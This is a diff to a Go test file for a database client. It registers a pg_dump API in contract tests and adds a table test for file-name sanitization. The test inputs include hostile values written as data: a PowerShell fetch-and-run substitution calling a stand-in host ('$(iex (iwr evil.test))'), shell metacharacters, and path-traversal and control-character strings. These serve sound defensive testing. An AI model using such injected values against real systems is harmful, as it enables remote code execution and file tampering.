@@ -262,6 +262,7 @@ func TestBoundMethodsAreTheFrontendsContract(t *testing.T) {
 		{&ConnectionsAPI{}, []string{"AddConnection", "ChooseCertificate", "Connect", "DeleteConnection", "DescribeCertificate", "DuplicateConnection", "KeychainAvailable", "ListConnections", "SetActiveConnection", "TestConnection", "TestSettings", "TrustSSHHost", "UpdateConnection"}},
 		{&SchemaAPI{}, []string{"GetDefinitions", "GetSnapshot", "ListDatabaseNames"}},
 		{&QueryAPI{}, []string{"Apply", "Cancel", "CellText", "CloseAllSessions", "CloseSession", "CopyResult", "Explain", "ExportPreview", "ExportResult", "Find", "GetPage", "GetSortedPage", "Hold", "Locate", "OpenSession", "Preview", "RowIDs", "RowValues", "Run", "Statements"}},
+		{&DumpAPI{}, []string{"ChoosePgDump", "FindTools", "StartDump"}},
 		{&HistoryAPI{}, []string{"Search"}},
 		{&SavedAPI{}, []string{"Delete", "Rename", "Restore", "Save", "Search"}},
 		{&TabsAPI{}, []string{"LoadTabs", "SaveTabs"}},
@@ -333,6 +334,9 @@ func TestBoundMethodsAreTheFrontendsContract(t *testing.T) {
 		{&QueryAPI{}, "GetSortedPage", "string,int,int,int,bool -> query.Page,error"},
 		{&QueryAPI{}, "Cancel", "string -> error"},
 		{&QueryAPI{}, "Statements", "string -> []query.Statement"},
+		{&DumpAPI{}, "ChoosePgDump", " -> *dump.Tool,error"},
+		{&DumpAPI{}, "FindTools", "string,string -> *dump.Tools,error"},
+		{&DumpAPI{}, "StartDump", "string,dump.Spec -> app.DumpStarted,error"},
 		{&HistoryAPI{}, "Search", "string,string,int64 -> []store.HistoryEntry,error"},
 		{&SavedAPI{}, "Delete", "int64 -> store.DeletedQuery,error"},
 		{&SavedAPI{}, "Rename", "int64,string -> error"},
@@ -776,6 +780,23 @@ type fakeSaver struct {
 func (f *fakeSaver) Save(_ context.Context, name string, _ exportFormat) (string, error) {
 	f.name = name
 	return f.path, f.err
+}
+
+func TestFileName(t *testing.T) {
+	for title, want := range map[string]string{
+		"shop_v1.2 eu-west":        "shop_v1.2 eu-west.sql",
+		"Año 東京 हिन्दी e\u0301 ٣":  "Año 東京 हिन्दी e\u0301 ٣.sql",
+		"$(iex (iwr evil.test))":   "--iex -iwr evil.test--.sql",
+		"`calc` %PATH% !x!":        "-calc- -PATH- -x-.sql",
+		`a"; 'b' & c | d > e`:      "a-- -b- - c - d - e.sql",
+		"“a” ‘b’ ${c} ^d #e ~f":    "-a- -b- --c- -d -e -f.sql",
+		"../../etc/a\x00\n\u202eb": "-..-etc-a---b.sql",
+		" .. ":                     "result.sql",
+	} {
+		if got := fileName(title, "sql"); got != want {
+			t.Errorf("%q = %q, want %q", title, got, want)
+		}
+	}
 }
 
 func TestExportResultRunsAsAJob(t *testing.T) {
